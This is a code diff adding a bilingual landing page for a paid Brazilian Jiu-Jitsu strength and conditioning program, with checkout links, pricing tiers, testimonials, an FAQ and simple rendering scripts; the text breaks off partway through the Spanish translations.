+      <header class="nav"><a class="logo" href="#top"><b>J</b><strong>JIU<span>FORGE</span></strong></a><nav class="navlinks"><a href="#problem" data-i18n="nav.plateau">The Plateau</a><a href="#system" data-i18n="nav.system">The System</a><a href="#included" data-i18n="nav.inside">Inside</a><a href="#faq" data-i18n="nav.faq">FAQ</a></nav><div class="lang" aria-label="Language selector"><button class="active" data-lang="en" aria-label="English"><span class="lang-flag" aria-hidden="true"><svg viewBox="0 0 18 18" role="img"><defs><clipPath id="usFlagClip"><circle cx="9" cy="9" r="9"/></clipPath></defs><g clip-path="url(#usFlagClip)"><rect width="18" height="18" fill="#fff"/><path fill="#d94a4a" d="M0 0h18v2H0zm0 4h18v2H0zm0 4h18v2H0zm0 4h18v2H0zm0 4h18v2H0z"/><rect width="8" height="10" fill="#315aa6"/><path fill="#fff" d="M1 1h1v1H1zm3 0h1v1H4zm3 0h1v1H7zM2 3h1v1H2zm3 0h1v1H5zm-4 2h1v1H1zm3 0h1v1H4zm3 0h1v1H7zM2 7h1v1H2zm3 0h1v1H5z"/></g></svg></span><span>EN</span></button><button data-lang="es" aria-label="Español"><span class="lang-flag" aria-hidden="true"><svg viewBox="0 0 18 18" role="img"><defs><clipPath id="esFlagClip"><circle cx="9" cy="9" r="9"/></clipPath></defs><g clip-path="url(#esFlagClip)"><rect width="18" height="18" fill="#f5c542"/><rect width="18" height="4.5" fill="#c83f4b"/><rect y="13.5" width="18" height="4.5" fill="#c83f4b"/><rect x="4" y="8" width="2" height="2" fill="#b45b35"/></g></svg></span><span>ES</span></button></div><button class="cta" onclick="window.location.href='https://pay.hotmart.com/F107120062P?checkoutMode=10&bid=1786518114362'" data-i18n="buttons.access">Start Training Today</button></header>
+      <main><section class="hero"><div class="hero-content"><span class="tag" data-i18n="hero.tag">JIUFORGE PERFORMANCE METHOD™</span><h1><span data-i18n="hero.titleStart">STOP GASSING OUT.</span><br><span class="blue" data-i18n="hero.titleEnd">DOMINATE EVERY ROUND.</span></h1><p data-i18n="hero.intro">Built around the JiuForge Performance Method™ to develop strength, conditioning, grip, recovery and match-ready endurance for serious Brazilian Jiu-Jitsu athletes.</p><div class="actions"><button class="cta" onclick="window.location.href='https://pay.hotmart.com/F107120062P?checkoutMode=10&bid=1786518114362'" data-i18n="buttons.access">Start Training Today</button><button class="outline" onclick="scrollToSection('included')" data-i18n="buttons.inside">Train With The JiuForge Method™</button></div><div class="price"><b>$9.90</b><del>$29</del><small data-i18n="hero.launch">Limited launch price</small></div><a href="https://pay.hotmart.com/U107126878P?checkoutMode=10&bid=1786517798021" target="_self" class="hero-secondary-link">Looking for a simpler start? Start with JiuForge Starter for only <span class="blue">$5</span> <span>→</span></a><div class="trust"><span data-i18n="trust.download">✓ Instant Access</span><span data-i18n="trust.lifetime">✓ Lifetime Access</span><span data-i18n="trust.pages">✓ 100+ Pages</span><span data-i18n="trust.secure">✓ Secure Checkout</span></div><div class="micro-trust"><span data-i18n="trust.micro1">✔ Used by athletes worldwide</span><span data-i18n="trust.micro2">✔ Built for every belt level</span><span data-i18n="trust.micro3">✔ Train anywhere</span><span data-i18n="trust.micro4">✔ 30-day money back guarantee</span></div></div><div class="hero-img"><div class="hero-glow"></div><img src="2233.png" loading="lazy" decoding="async" alt="JiuForge premium performance system artwork"></div></section>
+        <div class="global-trust-bar">
+          <span><span class="blue">★★★★★</span> 4.9/5 Athlete Rating</span>
+          <span>🌍 3,500+ Athletes Worldwide</span>
+          <span>⚡ Instant Digital Access</span>
+          <span>🛡️ 30-Day Money Back Guarantee</span>
+        </div>
+        <section class="section" id="problem"><div class="label" data-i18n="problem.label">The problem</div><h2 data-i18n="problem.title">You do not lose because of technique. You lose because your body quits before your mind does.</h2><p class="lead" data-i18n="problem.intro">The strongest athletes in the room are not always the most technical. They are the ones who stay sharp, stay strong and stay dangerous late into the match.</p><div class="cards" id="problemCards"></div></section>
+        <section class="section" id="system"><div class="label" data-i18n="system.label">The solution</div><h2 data-i18n="system.title">Build a body that matches your technique.</h2><p class="lead" data-i18n="system.intro">This is not a generic training plan. It is a performance framework built for grapplers who want to train with purpose, recover with discipline and compete with more force.</p><div class="qualities" id="qualities"></div></section>
+        <section class="section dark" id="included"><div class="label" data-i18n="included.label">What you get</div><h2 data-i18n="included.title">A complete performance system built specifically for Brazilian Jiu-Jitsu athletes.</h2><div class="features" id="features"></div><div class="bonus"><div><div class="section-label" data-i18n="bonus.label">ELITE BONUS CONTENT</div><h3 data-i18n="bonus.title">Premium support built into every training block.</h3></div><div class="bonus-items cards bonus-cards"><article class="card"><h4 data-i18n="bonus.card1Title">Elite Technique Video Vault</h4><p data-i18n="bonus.card1Text">See the exact movements, sequencing and positional detail that matter most in live sparring.</p></article><article class="card"><h4 data-i18n="bonus.card2Title">Guard Passing Masterclass</h4><p data-i18n="bonus.card2Text">Learn the pressure, angles and timing that make your passes more efficient and dangerous.</p></article><article class="card"><h4 data-i18n="bonus.card3Title">High Percentage Submission Series</h4><p data-i18n="bonus.card3Text">Build finishing fluency with attacks that are simple, sharp and effective under pressure.</p></article><article class="card"><h4 data-i18n="bonus.card4Title">Competition Drills Vault</h4><p data-i18n="bonus.card4Text">Train the exact habits that carry into hard rounds, long sparring sessions and tournament weeks.</p></article><article class="card"><h4 data-i18n="bonus.card5Title">Positional Control System</h4><p data-i18n="bonus.card5Text">Develop the patience and structure that win close matches and keep you ahead over time.</p></article></div></div></section>
+        <section class="video-showcase section" id="video"><div class="video-heading"><div class="label" data-i18n="video.label">Inside The JiuForge Elite System</div><h2 data-i18n="video.title">Inside The JiuForge Elite System<br><span class="blue">built for performance.</span></h2><p class="lead" data-i18n="video.intro">Take a look inside the complete JiuForge Performance Method™ and discover how elite grapplers build strength, conditioning, grip, recovery and match-ready endurance.</p></div><div class="video-frame"><video id="systemVideo" controls preload="metadata" playsinline poster="https://jiu-jitsu-evolve.lovable.app/assets/pages-preview-B0BNnjVh.jpg"><source src="entregtavel.mp4" type="video/mp4">Your browser does not support HTML5 video.</video><button class="play-button" id="playVideo" aria-label="Play video"><span>▶</span></button><div class="video-meta"><span data-i18n="video.meta">JIUFORGE / PERFORMANCE METHOD™</span><span>01:24</span></div></div><div class="video-value"><article><b>▧</b><h3 data-i18n="video.manualTitle">Performance Blueprint</h3><p data-i18n="video.manualText">A structured training system built around strength, conditioning, recovery and competition readiness.</p></article><article><b>◉</b><h3 data-i18n="video.libraryTitle">Elite Technique Library</h3><p data-i18n="video.libraryText">Guard passing · Submissions · Competition drills · Positional control</p></article><article><b>∞</b><h3 data-i18n="video.lifetimeTitle">Lifetime Access</h3><p data-i18n="video.lifetimeText">Train on your schedule. Revisit the system whenever you need it.</p></article></div></section>
+        <section class="value-banner section"><div class="label" data-i18n="value.label">Everything You Need To Become A Better Grappler</div><h2 data-i18n="value.title">Everything You Need To Become A Better Grappler.</h2><p class="lead" data-i18n="value.intro">The JiuForge Performance Method™ combines strength, conditioning, grip development, recovery and mobility into one structured system built to help you perform better on the mats and train with more intent between sessions.<br><br>Every block is designed to make you more durable, more explosive and more ready for the demands of real competition.</p><div class="value-items"><span>◉ <b data-i18n="value.library">Elite Technique Library</b></span><span>🥋 <b data-i18n="value.system">Competition Performance System</b></span><span>▧ <b data-i18n="value.manual">Performance Blueprint</b></span><span>∞ <b data-i18n="value.lifetime">Lifetime Access</b></span></div><div class="today-price"><small data-i18n="value.today">LIMITED-TIME LAUNCH OFFER</small><strong>$9.90</strong><span data-i18n="value.details">✓ Instant digital access&nbsp;&nbsp; · &nbsp;&nbsp;✓ Lifetime updates&nbsp;&nbsp; · &nbsp;&nbsp;✓ Secure checkout</span><p data-i18n="value.micro">Train Smarter.<br>Recover Faster.<br>Dominate Longer.</p><button class="cta" onclick="window.location.href='https://pay.hotmart.com/F107120062P?checkoutMode=10&bid=1786518114362'" data-i18n="buttons.startToday">START TRAINING TODAY <span>→</span></button></div></section>
+        <section class="section"><div class="label" data-i18n="outcome.label">The outcome</div><h2 data-i18n="outcome.title">What changes on the mat.</h2><div class="qualities" id="outcomes"></div></section>
+        <section class="section preview"><div><div class="label" data-i18n="preview.label">Product preview</div><h2 data-i18n="preview.title">Built By Grapplers. Designed To Win.</h2><p class="lead" data-i18n="preview.intro">Every section of the system is organized to help you perform better on the mats—not just in the gym.</p></div><img src="99.png" alt="JiuForge performance system pages"></section>
+        <section class="section dark difference-section"><div class="label" data-i18n="difference.label">Why this is different</div><h2 data-i18n="difference.title">This Isn't Another Workout Program.</h2><p class="lead" data-i18n="difference.intro">The JiuForge Performance Method™ was designed specifically for Brazilian Jiu-Jitsu athletes.</p><div class="cards"><article class="card"><h3 data-i18n="difference.card1Title">Built specifically for grapplers.</h3><p data-i18n="difference.card1Text">Every training block is shaped around the demands of real grappling, competition and recovery.</p></article><article class="card"><h3 data-i18n="difference.card2Title">Every workout has a purpose.</h3><p data-i18n="difference.card2Text">Nothing is random. Every session is built to improve performance, durability and long-term consistency.</p></article><article class="card"><h3 data-i18n="difference.card3Title">Structured around competition performance.</h3><p data-i18n="difference.card3Text">The system is designed for the way athletes actually train, peak and recover between hard weeks.</p></article><article class="card"><h3 data-i18n="difference.card4Title">Designed to help you roll longer.</h3><p data-i18n="difference.card4Text">Improve grip, conditioning, recovery and confidence so you stay dangerous late into every round.</p></article></div><div class="compare-table"><div class="compare-row"><span><strong data-i18n="difference.leftTitle">Generic Workout Programs</strong></span><span><strong data-i18n="difference.rightTitle">JiuForge Performance Method™</strong></span></div><div class="compare-row"><span data-i18n="difference.left1">❌ Random exercises</span><span data-i18n="difference.right1">✅ Built for Brazilian Jiu-Jitsu</span></div><div class="compare-row"><span data-i18n="difference.left2">❌ Generic strength plans</span><span data-i18n="difference.right2">✅ Competition-focused</span></div><div class="compare-row"><span data-i18n="difference.left3">❌ No BJJ focus</span><span data-i18n="difference.right3">✅ Structured progression</span></div><div class="compare-row"><span data-i18n="difference.left4">❌ No grip specialization</span><span data-i18n="difference.right4">✅ Recovery protocols and grip development</span></div></div></section><section class="section reviews"><div class="label" data-i18n="reviews.label">Athletes</div><h2 data-i18n="reviews.title">What serious athletes say.</h2><div class="review-grid" id="reviews"></div></section>
+        <section class="section" id="faq"><div class="label" data-i18n="faq.label">FAQ</div><h2 data-i18n="faq.title">Questions, answered.</h2><div id="faqs"></div></section>
+        <section class="section plans" id="plans"><div class="label" data-i18n="plans.label">CHOOSE YOUR TRAINING SYSTEM</div><h2 data-i18n="plans.title">Find the perfect plan for your journey.</h2><p class="plans-intro" data-i18n="plans.intro">Whether you're just getting started or preparing to dominate competitions, there's a JiuForge system built for your goals.</p><div class="plans-micro" data-i18n="plans.micro">Train Smarter.<br>Recover Faster.<br>Roll Longer.<br>Become More Dangerous.</div><div class="plan-grid"><article class="plan essentials-plan"><div class="plan-kicker" data-i18n="plans.essentialsKicker">BEST FOR BEGINNERS</div><h3 data-i18n="plans.essentialsName">JIUFORGE ESSENTIALS</h3><div class="plan-price">$5</div><small class="payment-note" data-i18n="plans.payment">One-time payment</small><p data-i18n="plans.essentialsText">Build a stronger foundation with the essential off-mat training system for Brazilian Jiu-Jitsu.</p><div id="essentialsFeatures"></div><button class="outline" onclick="window.location.href='https://pay.hotmart.com/U107126878P?checkoutMode=10&bid=1786517798021'" data-i18n="buttons.essentials">GET ESSENTIALS</button></article><article class="plan pro"><span class="popular" data-i18n="plans.popular">★ MOST POPULAR</span><div class="plan-kicker" data-i18n="plans.proKicker">THE COMPLETE SYSTEM</div><h3 data-i18n="plans.proName">JIUFORGE PERFORMANCE PRO</h3><div class="plan-price">$9.90</div><small class="payment-note" data-i18n="plans.payment">One-time payment</small><p data-i18n="plans.proText">Unlock the complete JiuForge Performance System with exclusive video instruction and advanced training protocols.</p><div id="proFeatures"></div><button class="cta" onclick="window.location.href='https://pay.hotmart.com/F107120062P?checkoutMode=10&bid=1786518114362'" data-i18n="buttons.pro">START TRAINING TODAY</button></article></div><div class="plan-comparison"><div><strong data-i18n="plans.essentialsName">ESSENTIALS</strong><span data-i18n="plans.compareEssentials">✓ 50 Pages<br>✓ Core Training<br>✓ Training Manual</span></div><div class="comparison-pro"><strong data-i18n="plans.proName">PERFORMANCE PRO</strong><span data-i18n="plans.comparePro">✓ 100+ Pages<br>✓ Video Library<br>✓ Guard Passing<br>✓ Submission Tutorials<br>✓ Competition Drills<br>✓ Recovery Protocols<br>✓ Lifetime Updates</span></div></div><div class="plan-trust"><span data-i18n="plans.secure">▣ Secure Checkout</span><span data-i18n="plans.download">⚡ Instant Download</span><span data-i18n="plans.lifetime">∞ Lifetime Access</span><span data-i18n="plans.guarantee">▣ 30-Day Money Back Guarantee</span></div></section>
+        <section class="final" id="buy"><div class="label" data-i18n="final.label">Every great roll starts before you step on the mat.</div><h2 data-i18n="final.title">Build the strength, conditioning and endurance to become the athlete your technique deserves.</h2><p data-i18n="final.text">Start training with the complete JiuForge Elite performance system.</p><button class="cta" onclick="window.location.href='https://pay.hotmart.com/F107120062P?checkoutMode=10&bid=1786518114362'" data-i18n="buttons.accessPrice">Unlock The Complete System</button><small data-i18n="final.note">Launch price ends soon · Secure checkout</small></section></main>
+      <footer><a class="logo" href="#top"><b>J</b><strong>JIU<span>FORGE</span></strong></a><p data-i18n="footer.text">Off-mat performance for Jiu-Jitsu athletes.</p><div><a href="#top" data-i18n="footer.terms">Terms</a><a href="#top" data-i18n="footer.privacy">Privacy Policy</a><a href="#top" data-i18n="footer.support">Support</a></div></footer>
+    </div>
+    <script>
+      const en={problems:[['Poor conditioning','You are technical in round one and a passenger by round four.'],['Weak grip','Your grips fail before your positions do, and control disappears.'],['Low endurance','Recovery between rounds takes longer than the round itself.'],['Slow progress','Months of mat time with no measurable physical improvement.'],['Recurring injuries','Knees, shoulders and lower back that never fully heal.'],['No structured plan','Random lifting, random cardio, random results.']],qualities:['Strength','Mobility','Conditioning','Grip','Recovery','Flexibility','Explosiveness','Balance'],items:['100+ Pages','Workout Plans','Strength Routines','Conditioning','Recovery','Mobility','Grip Training','Warm-up','Stretching','Training Schedule'],outcomes:['Train Smarter','Improve Conditioning','Increase Grip Strength','Move Better','Reduce Injuries','Recover Faster','Roll Longer','Become More Athletic'],reviews:[['Marcus Reyes','Austin, USA · Purple Belt','Six weeks in and my fourth round feels like my first.','1.jpg'],['Elena Duarte','Madrid, Spain · Brown Belt','I stopped guessing what to do in the gym.','5.jpg'],['Diego Santana','Miami, USA · Black Belt','This is the first program written like it was made by someone who competes.','2.jpg']]};const es={...en,problems:[['Mal acondicionamiento','Tecnico en el primer round y pasajero en el cuarto.'],['Agarre debil','Tus agarres fallan antes que tus posiciones.'],['Baja resistencia','Recuperarte entre rounds tarda mas que el propio round.'],['Progreso lento','Meses de tatami sin mejora fisica medible.'],['Lesiones recurrentes','Rodillas, hombros y espalda que nunca sanan del todo.'],['Sin plan estructurado','Pesas al azar, cardio al azar, resultados al azar.']],qualities:['Fuerza','Movilidad','Acondicionamiento','Agarre','Recuperacion','Flexibilidad','Explosividad','Equilibrio'],items:['100+ Paginas','Planes de entrenamiento','Rutinas de fuerza','Acondicionamiento','Recuperacion','Movilidad','Entrenamiento de agarre','Calentamiento','Estiramientos','Calendario'],outcomes:['Entrena mejor','Mejora tu cardio','Aumenta tu agarre','Muevete mejor','Reduce lesiones','Recuperate rapido','Rueda mas tiempo','Se mas atletico']};let state=en;const a='https://jiu-jitsu-evolve.lovable.app/assets/';function render(){document.querySelector('#problemCards').innerHTML=state.problems.map((x,i)=>`<article><small>0${i+1}</small><div><h3>${x[0]}</h3><p>${x[1]}</p></div><b>×</b></article>`).join('');document.querySelector('#qualities').innerHTML=state.qualities.map((x,i)=>`<div><span>0${i+1}</span><strong>${x}</strong><b>→</b></div>`).join('');document.querySelector('#features').innerHTML=state.items.map((x,i)=>`<article><span class="blue">${i?'✓':'✦'}</span><h3>${x}</h3><p>A full performance manual, with clear progressions built for grapplers.</p></article>`).join('');document.querySelector('#outcomes').innerHTML=state.outcomes.map((x,i)=>`<div><span>0${i+1}</span><strong>${x}</strong></div>`).join('');document.querySelector('#reviews').innerHTML=state.reviews.map(x=>`<article class="review"><div class="blue">★★★★★</div><p>“${x[2]}”</p><div class="reviewer"><img src="${x[3]}" class="testimonial-avatar" alt="${x[0]}"><span><b>${x[0]}</b><br>${x[1]}</span></div></article>`).join('');document.querySelector('#faqs').innerHTML=['Is this for beginners or advanced athletes?','How do I receive the guide?','Do I need a full gym?','How much time per week does it take?','Is it available in Spanish?','What if it is not for me?'].map((x,i)=>`<button class="faq-row" onclick="this.classList.toggle('open')"><b>0${i+1}</b> ${x}<p>Yes. The system includes clear progressions, instant delivery, equipment alternatives and a 30-day guarantee.</p></button>`).join('')}render();document.querySelectorAll('[data-lang]').forEach(b=>b.onclick=()=>{state=b.dataset.lang==='es'?es:en;document.querySelectorAll('[data-lang]').forEach(x=>x.classList.toggle('active',x===b));render()});
+      const video=document.getElementById('systemVideo');const play=document.getElementById('playVideo');play.addEventListener('click',()=>{video.play();play.style.opacity='0';play.style.pointerEvents='none'});video.addEventListener('pause',()=>{play.style.opacity='1';play.style.pointerEvents='auto'});
+    </script>
+    <script>
+      const translations={
+        en:{nav:{plateau:'The Plateau',system:'The System',inside:'Inside',faq:'FAQ'},buttons:{access:'Start Training Today',inside:"Train With The JiuForge Method™",accessCaps:'START TRAINING TODAY',essentials:'Become A Better Grappler',pro:'Unlock The Complete System',accessPrice:'Unlock The Complete System',startToday:'Unlock The Complete System'},hero:{tag:'PREMIUM PERFORMANCE SYSTEM',titleStart:'STOP<br class="mobile-only">GASSING OUT.',titleEnd:'DOMINATE<br class="mobile-only">EVERY ROUND.',intro:'Built for serious Brazilian Jiu-Jitsu athletes who want to roll harder, recover faster, build crushing grip strength and dominate every round.',launch:'Limited launch price'},trust:{download:'✓ Instant Access',lifetime:'✓ Lifetime Access',pages:'✓ 100+ Pages',secure:'✓ Secure Checkout'},problem:{label:'The problem',title:'You do not lose because of technique. You lose because your body quits before your mind does.',intro:'The strongest athletes in the room are not always the most technical. They are the ones who stay sharp, stay strong and stay dangerous late into the match.'},system:{label:'The solution',title:'Build a body that matches your technique.',intro:'This is not a generic training plan. It is a performance framework built for grapplers who want to train with purpose, recover with discipline and compete with more force.'},included:{label:'What you get',title:'A complete performance system built for the athlete, not the spreadsheet.'},bonus:{label:'ELITE BONUS CONTENT',title:'Premium support built into every training block.',card1Title:'Elite Technique Video Vault',card1Text:'See the exact movements, sequencing and positional detail that matter most in live sparring.',card2Title:'Guard Passing Masterclass',card2Text:'Learn the pressure, angles and timing that make your passes more efficient and dangerous.',card3Title:'High Percentage Submission Series',card3Text:'Build finishing fluency with attacks that are simple, sharp and effective under pressure.',card4Title:'Competition Drills Vault',card4Text:'Train the exact habits that carry into hard rounds, long sparring sessions and tournament weeks.',card5Title:'Positional Control System',card5Text:'Develop the patience and structure that win close matches and keep you ahead over time.'},video:{label:'Inside The JiuForge Elite System',title:'Inside The JiuForge Elite System<br><span class="blue">built for performance.</span>',intro:'Take a look inside the complete JiuForge Performance Method™ and discover how elite grapplers build strength, conditioning, grip, recovery and match-ready endurance.',meta:'JIUFORGE / PERFORMANCE METHOD™',manualTitle:'Performance Blueprint',manualText:'A structured training system built around strength, conditioning, recovery and competition readiness.',libraryTitle:'Elite Technique Library',libraryText:'Guard passing · Submissions · Competition drills · Positional control',lifetimeTitle:'Lifetime Access',lifetimeText:'Train on your schedule. Revisit the system whenever you need it.'},value:{label:'Train like the top 1%',title:'A complete off-mat performance system for Brazilian Jiu-Jitsu.',intro:'This is how elite athletes build the engine behind their game: stronger legs, sharper conditioning, better recovery and more control when the match gets heavy.<br><br>Built for athletes who want more than effort. They want results.',library:'Elite Technique Video Vault',system:'Performance Framework',manual:'12-Week Performance Blueprint',lifetime:'Lifetime Access',today:'LIMITED-TIME LAUNCH OFFER',details:'✓ Instant access&nbsp;&nbsp; · &nbsp;&nbsp;✓ Lifetime updates&nbsp;&nbsp; · &nbsp;&nbsp;✓ Secure checkout',micro:'Train Smarter.<br>Recover Faster.<br>Dominate Longer.'},outcome:{label:'The outcome',title:'What changes on the mat.'},preview:{label:'Product preview',title:'Built By Grapplers. Designed To Win.',intro:'Every section of the system is organized to help you perform better on the mats—not just in the gym.'},reviews:{label:'Athletes',title:'Trusted by competitors and serious hobbyists.'},faq:{label:'FAQ',title:'Questions, answered.',questions:['Is this built for beginners or advanced athletes?','How do I get access?','Do I need a full gym?','How much time do I need each week?','Is this really built for BJJ?','What if it is not for me?'],answers:['Both. The system is built to scale with your level and your schedule.','You get instant access as soon as your order is confirmed.','No. The system works with minimal equipment and home alternatives.','Most athletes train 3 to 5 focused hours each week.','Yes. Every protocol is designed around grappling, recovery and competition demands.','You are covered by a 30-day money-back guarantee.']},plans:{label:'CHOOSE YOUR TRAINING SYSTEM',title:'Find the perfect plan for your journey.',intro:'Whether you are building your foundation or preparing for your next competition, there is a JiuForge system built for your level.',micro:'Train Smarter.<br>Recover Faster.<br>Roll Longer.<br>Become More Dangerous.',essentialsKicker:'BEST FOR BUILDING YOUR FOUNDATION',essentialsName:'JIUFORGE STARTER',essentialsText:'Perfect for athletes building their foundation with a structured performance system that still feels practical and direct.',proKicker:'THE COMPLETE SYSTEM',popular:'★ MOST POPULAR',proName:'JIUFORGE ELITE',proText:'Everything inside Starter plus the complete Elite Performance System, exclusive video instruction and advanced competition protocols.',payment:'One-time payment',essentials:['✓ Complete Performance Blueprint','✓ Strength Fundamentals','✓ Competition Conditioning Basics','✓ Mobility Routines','✓ Weekly Training Structure','✓ Instant Access','✓ Lifetime Access'],pro:['✓ Complete Performance System','✓ Elite Technique Video Vault','✓ Guard Passing Masterclass','✓ High Percentage Submission Series','✓ Competition Drills Vault','✓ Advanced Strength Programming','✓ Recovery Blueprint','✓ Grip Domination System','✓ Lifetime Updates','✓ Instant Access'],compareEssentials:'✓ Performance Blueprint<br>✓ Core Training<br>✓ Competition Basics',comparePro:'✓ Performance Method™<br>✓ Elite Video Vault<br>✓ Guard Passing<br>✓ High Percentage Submissions<br>✓ Competition Drills<br>✓ Recovery Protocols<br>✓ Lifetime Updates',secure:'🔒 Secure checkout',download:'⚡ Instant access',lifetime:'♾ Lifetime access',guarantee:'🛡 30-day money-back guarantee'},final:{label:'Every great roll starts before you step on the mat.',title:'Build the strength, conditioning and endurance to become the athlete your technique deserves.',text:'Start training with the complete JiuForge Elite performance system.',note:'Launch price ends soon · Secure checkout'},footer:{text:'Off-mat performance for serious Jiu-Jitsu athletes.',terms:'Terms',privacy:'Privacy Policy',support:'Support'},problems:[['You gas out after two rounds.','The match starts clean, then your pace falls apart.'],['Your grip gives out first.','You lose control before you lose the position.'],['Bigger opponents overwhelm you.','Your body is not built to absorb pressure and keep moving.'],['Recovery is too slow.','You feel beat up before your next session.'],['You are training hard but not getting better.','Effort is not the same thing as progress.'],['You need a real plan.','Random training creates random results.']],qualities:['Strength','Mobility','Conditioning','Grip','Recovery','Flexibility','Explosiveness','Balance'],includedItems:['12-Week Performance Blueprint','Competition Conditioning Protocol','Grip Domination System','Athlete Recovery Blueprint','Mobility & Injury Prevention','Competition Training Calendar'],includedDescriptions:['A structured performance framework built around strength, conditioning and competition readiness.','Develop the endurance to keep attacking when everyone else begins to slow down.','Build crushing grip strength that lasts from the opening exchange to the final seconds of every round.','Recover faster so you can train harder, more often and with less accumulated fatigue.','Move more freely, protect your joints and reduce the physical wear that limits long-term progress.','Know exactly what to train every week without guessing or wasting time.'],outcomes:['Roll Hard Every Round','Recover Like A Professional Athlete','Dominate Bigger Opponents','Explode Out Of Bad Positions','Build Competition-Level Conditioning','Develop Relentless Grip Strength','Become Stronger Without Sacrificing Mobility'],reviews:[['Marcus Reyes','Austin, USA · Purple Belt','Conditioning has always been my weak point. After 6 weeks, my fourth round feels as explosive as my first.','1.jpg'],['Elena Duarte','San Diego, USA · Brown Belt','Finally, a system that prioritizes recovery. I am training harder but waking up with zero joint pain.','5.jpg'],['Diego Santana','Miami, USA · Black Belt','The structure gives me absolute confidence. I step on the mat knowing my body is ready for anything.','2.jpg'],['Lucas Silva','London, UK · Blue Belt','My grips used to burn out instantly. Now my grips are crushing and they last the entire match.','3.jpg'],['Jordan Lee','Toronto, CAN · Purple Belt','I used this for my last competition camp. I have never felt more dangerous and explosive in a tournament.','4.jpg']]},
+        es:{nav:{plateau:'El estancamiento',system:'El sistema',inside:'Contenido',faq:'Preguntas'},buttons:{access:'Acceso instantáneo',inside:'Ver contenido',accessCaps:'ACCEDER AHORA',essentials:'Obtener Essentials - $5',pro:'Obtener Performance PRO - $9.90',accessPrice:'Acceso instantáneo - $9.90'},hero:{tag:'El sistema de rendimiento fuera del tatami',titleStart:'DEJA DE<br class="mobile-only">QUEDARTE SIN AIRE.',titleEnd:'DOMINA<br class="mobile-only">CADA ROUND.',intro:'Un sistema estructurado de más de 100 páginas para atletas de Jiu-Jitsu Brasileño: fuerza, acondicionamiento, agarre y recuperación, semana a semana.',launch:'Precio especial de lanzamiento'},trust:{download:'✓ Descarga instantánea',lifetime:'✓ Acceso de por vida',pages:'✓ Más de 100 páginas',secure:'✓ Pago Seguro'},problem:{label:'El problema real',title:'Rodar más duro no es un plan de entrenamiento.',intro:'La mayoría se estanca después del cinturón azul, no por falta de técnica, sino porque su cuerpo no puede seguirle el ritmo.'},system:{label:'La solución',title:'Un sistema completo de rendimiento.',intro:'Ocho cualidades físicas, entrenadas en el orden correcto y adaptadas a tu agenda de tatami.'},included:{label:'Qué incluye',title:'Todo lo que necesitas. Nada que sobre.'},bonus:{label:'Bonos exclusivos',title:'Contenido premium incluido solo con Performance PRO.',proOnly:'Solo PRO',technique:'Biblioteca de técnicas',guard:'Lecciones de pase de guardia',submissions:'Tutoriales de sumisiones'},video:{label:'Mira el sistema en acción',title:'Mira el sistema<br><span class="blue">cobrar vida.</span>',intro:'Mira una vista previa del sistema completo JiuForge Performance PRO, incluido el manual y los vídeos exclusivos.',meta:'JIUFORGE / PERFORMANCE PRO',manualTitle:'Manual de rendimiento de más de 100 páginas',manualText:'Programa estructurado de fuerza, acondicionamiento, agarre y recuperación.',libraryTitle:'Biblioteca exclusiva de técnicas',libraryText:'Pase de guardia · Sumisiones · Drills de competición · Control posicional',lifetimeTitle:'Acceso de por vida',lifetimeText:'Mira desde cualquier lugar. Estudia a tu ritmo. Acceso ilimitado para siempre.'},value:{label:'Todo incluido hoy',title:'No es solo un PDF.<br><span class="blue">Es tu sistema completo.</span>',manual:'Manual de más de 100 páginas',library:'Biblioteca exclusiva de vídeos',lifetime:'Acceso de por vida',today:'SOLO HOY',details:'Descarga instantánea&nbsp;&nbsp; · &nbsp;&nbsp;Actualizaciones de por vida&nbsp;&nbsp; · &nbsp;&nbsp;Pago seguro'},outcome:{label:'El resultado',title:'Lo que cambia en el tatami.'},preview:{label:'Vista previa',title:'Diseñado como un manual profesional.',intro:'Diseños limpios, ejercicios, zonas de intensidad y tablas imprimibles, legibles en móvil, tablet o papel.'},reviews:{label:'Atletas',title:'Elegido por competidores y aficionados.'},faq:{label:'Preguntas',title:'Preguntas, respondidas.',questions:['¿Es para principiantes o atletas avanzados?','¿Cómo recibo la guía?','¿Necesito un gimnasio completo?','¿Cuánto tiempo semanal requiere?','¿Está disponible en español?','¿Qué pasa si no es para mí?'],answers:['Sí. El sistema incluye progresiones claras para atletas nuevos y competidores avanzados.','Recibirás un enlace seguro de descarga justo después del pago.','No. Incluye alternativas para casa, garaje y gimnasio completo.','Calcula entre 3 y 5 horas semanales además de tus sesiones de tatami.','Sí. La interfaz y todo el contenido principal están disponibles en español.','Estás cubierto por nuestra garantía de devolución de 30 días.']},plans:{label:'Dos versiones',title:'Elige tu sistema de entrenamiento',essentialsName:'JiuForge Essentials',essentialsText:'El punto de partida perfecto para mejorar tu preparación física de forma simple y eficaz.',proName:'JiuForge Performance PRO',proText:'El sistema completo: 12 semanas de entrenamiento estructurado y una biblioteca exclusiva de técnicas.',essentials:['Más de 50 páginas','Sistema de fuerza','Acondicionamiento','Entrenamiento de agarre','Acceso de por vida'],pro:['Más de 100 páginas','Programa de 12 semanas','Protocolos de recuperación','Plantillas semanales','Biblioteca de técnicas','Acceso de por vida']},final:{label:'Tu próximo round empieza aquí',title:'Entrena mejor. Rueda más duro. Recupérate rápido.',text:'Accede al sistema completo JiuForge Performance PRO.',note:'El precio de lanzamiento termina pronto · Pago seguro'},footer:{text:'Rendimiento fuera del tatami para atletas de Jiu-Jitsu.',terms:'Términos',privacy:'Privacidad',support:'Soporte'},problems:[['Mal acondicionamiento','Técnico en el primer round y pasajero en el cuarto.'],['Agarre débil','Tus agarres fallan antes que tus posiciones.'],['Baja resistencia','Recuperarte entre rounds tarda más que el propio round.'],['Progreso lento','Meses de tatami sin mejora física medible.'],['Lesiones recurrentes','Rodillas, hombros y espalda que nunca sanan del todo.'],['Sin plan estructurado','Pesas al azar, cardio al azar, resultados al azar.']],qualities:['Fuerza','Movilidad','Acondicionamiento','Agarre','Recuperación','Flexibilidad','Explosividad','Equilibrio'],includedItems:['Más de 100 páginas','Planes de entrenamiento','Rutinas de fuerza','Acondicionamiento','Recuperación','Movilidad','Entrenamiento de agarre','Calentamiento','Estiramientos','Calendario'],outcomes:['Entrena mejor','Mejora tu cardio','Aumenta tu agarre','Muévete mejor','Reduce lesiones','Recupérate rápido','Rueda más tiempo','Sé más atlético'],reviews:[['Marcus Reyes','Austin, EE. UU. · Cinturón morado','Seis semanas y mi cuarto round se siente como el primero. Mi control de lapel por fin aguanta.','1.jpg'],['Elena Duarte','Madrid, España · Cinturón marrón','Dejé de adivinar qué hacer en el gimnasio. Todo está programado alrededor del tatami.','5.jpg'],['Diego Santana','Miami, EE. UU. · Cinturón negro','Este es el primer programa escrito por alguien que 